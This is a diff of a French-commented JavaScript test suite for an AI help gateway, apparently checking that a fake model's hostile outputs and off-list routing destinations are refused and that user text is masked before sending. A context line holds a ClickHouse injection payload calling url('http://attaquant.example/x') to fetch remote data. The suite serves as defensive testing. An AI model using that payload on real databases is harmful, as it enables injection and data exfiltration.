@@ -710,11 +710,14 @@ const CH = process.env.PASSERELLE_CLICKHOUSE_LOCAL || process.env.CLICKHOUSE_LOC
 {
   // Le faux modèle répond selon la demande : il voit tout ce qui part, et peut proposer juste, faux ou hostile
   let mode = 'juste';
+  let routeReply = J({ destination: 'watcher', confidence: 0.8, reason: 'des seuils et des notifications' });
   const fake = await fakeModel({
     tls: CERTS,
     token: TOKEN,
     script: (req, body) => {
       const last = body.messages.at(-1).content;
+      // Aiguillage de l’accueil : une destination de la liste fermée (ou une réponse hors liste, pour le refus)
+      if (/^Tu aiguilles/.test(body.messages[0].content)) return { content: routeReply };
       if (mode === 'hostile')
         return { content: answer("message IN (SELECT c1 FROM url('http://attaquant.example/x', CSV, 'c1 String'))") };
       if (mode === 'corrige')
@@ -962,6 +965,44 @@ server:
     'GET /ui/aihelp.js : module servi sans jeton, son empreinte est dans la CSP de la page',
     `${mod.status} ${mod.headers.get('content-type')} ${csp.slice(0, 120)}`
   );
+  // Accueil : la phrase seule, masquée ; une destination de la liste fermée ; un contenu collé ne part jamais
+  {
+    const n0 = fake.seen.length;
+    r = await post('/v1/ai-help/intent', { text: 'reprendre les seuils de supervision que reçoit admin@acme.fr' });
+    const sent = fake.seen.length > n0 ? J(fake.seen.at(-1).body.messages) : '';
+    check(
+      r.status === 200 &&
+        r.json.destination === 'watcher' &&
+        r.json.reason === 'des seuils et des notifications' &&
+        Array.isArray(r.json.local),
+      'POST /v1/ai-help/intent : la destination choisie par le modèle, sa raison, et ce que proposait l’aiguillage local',
+      J(r.json)
+    );
+    check(
+      sent.includes('seuils de supervision') && !sent.includes('admin@acme.fr') && sent.includes('exemple.invalid'),
+      'POST /v1/ai-help/intent : la phrase part masquée (adresse e-mail remplacée)',
+      sent.slice(0, 300)
+    );
+    const n1 = fake.seen.length;
+    r = await post('/v1/ai-help/intent', {
+      text: '203.0.113.10 - - [01/May/2026:10:00:00 +0200] "GET /index.html HTTP/1.1" 200 5320'
+    });
+    check(
+      r.status === 400 && /contenu reconnu/.test(r.json.error) && fake.seen.length === n1,
+      'POST /v1/ai-help/intent : un contenu collé (ligne de journal) est refusé, rien n’est envoyé au modèle',
+      J(r.json)
+    );
+    r = await post('/v1/ai-help/intent', { text: 'x'.repeat(301) });
+    check(r.status === 413 && fake.seen.length === n1, 'POST /v1/ai-help/intent : phrase trop longue → 413', J(r.json));
+    routeReply = J({ destination: 'https://attaquant.example', confidence: 1, reason: 'clique ici' });
+    r = await post('/v1/ai-help/intent', { text: 'où aller pour mes trucs' });
+    check(
+      r.status === 502 && /destination inconnue/.test(r.json.error),
+      'POST /v1/ai-help/intent : une destination hors liste est refusée (502)',
+      J(r.json)
+    );
+    routeReply = J({ destination: 'watcher', confidence: 0.8, reason: 'des seuils et des notifications' });
+  }
   // Domaine exclu, AI help non prêt, travail inconnu
   r = await post('/v1/ai-help/jobs', { domain: 'logs', input: 'x y z' });
   check(
